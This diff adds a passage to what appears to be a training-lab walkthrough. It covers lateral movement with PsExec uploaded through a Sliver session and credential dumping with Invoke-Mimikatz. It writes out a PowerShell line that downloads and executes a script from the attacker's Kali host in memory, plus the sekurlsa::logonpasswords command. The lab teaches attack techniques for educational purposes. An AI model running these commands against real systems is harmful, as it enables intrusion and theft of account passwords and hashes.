@@ -102,3 +102,53 @@ Shown in the last 3 screenshots.
 
 ### 1.4. PsExec
 
+First, on kali, we must download sysinternals suite from https://learn.microsoft.com/en-us/sysinternals/downloads/sysinternals-suite
+
+Move it to /var/www/html/files and unzip it
+
+![image](https://github.com/user-attachments/assets/45b9dca0-d427-44e5-91e6-5b8898950a88)
+
+![image](https://github.com/user-attachments/assets/902beb56-a5a0-4f16-b68e-3c2f3fca52a8)
+
+We will upload ```PSExec64.exe``` to sliver, renaming it ```ps.exe``` with ```upload `/var/www/html/files/PsExec64.exe` `C:\Users\Public\ps.exe````
+
+![image](https://github.com/user-attachments/assets/b3ac51c8-523a-4679-a7c0-49413cc87da9)
+
+
+Now, on wks01 (the victim system), open command prompt, chang directory to ```C:\Users\Public``` and run PSexec.exe at the domain level by running ```.ps.exe -accepteula \\ad01.jake.local -u jake -i -s cmd.exe```
+
+use the password from earlier when prompted, if successful it should look like this:
+
+## Deliverable #6 - Submit proof of successfully running CMD on the victim's system
+
+![image](https://github.com/user-attachments/assets/760c0b18-da2e-4b27-9aae-ebefefecb7f9)
+
+### 1.5. Mimikatz
+
+Here, we will simulate the usage of Mimikatz. Back on kali, we will clone Mimikatz with ```git clone https://github.com/g4uss47/Invoke-Mimikatz```
+
+![image](https://github.com/user-attachments/assets/8166ad46-dba9-495e-9526-a73b2cac21d0)
+
+Next, we must copy ```Invoke-Mimikatz.ps1``` to the webserver file directory with ```sudo cp Invoke-Mimikatz/Invoke-Mimikatz.ps1 /var/www/html/files```
+
+![image](https://github.com/user-attachments/assets/fc457f51-0618-448d-9a30-fb5bdf7b199a)
+
+Now back on the sliver client (with the open session to wks01), run ```shell``` to start a shell
+
+![image](https://github.com/user-attachments/assets/46102d13-5a65-49a3-abbf-d47d267f8278)
+
+From this shell, we will use Method #1, running Mimikatz directly from memory.
+
+First run ```(New-Object System.Net.WebClient).DownloadString('http://10.0.5.110/files/Invoke-Mimikatz.ps1') | IEX``` (make sure to swap this IP out for your own kali VM's IP)
+
+Then run ```Invoke-Mimikatz -Command "sekurlsa::logonpasswords"
+
+![image](https://github.com/user-attachments/assets/c479e9b2-7f56-4166-90a4-f0c58fb08837)
+
+It will take a minute to load, but you should eventually get output like this:
+
+![image](https://github.com/user-attachments/assets/6ee6c9a4-e2c9-4c6a-b8f8-850a9695b5aa)
+
+If you scroll through this list, you will see that Mimikatz has has extracted passwords and hashes for accounts on the system. That is cool, but also scary!
+
+![image](https://github.com/user-attachments/assets/0030e3a9-be3c-4957-847f-d0b20eed6f30)
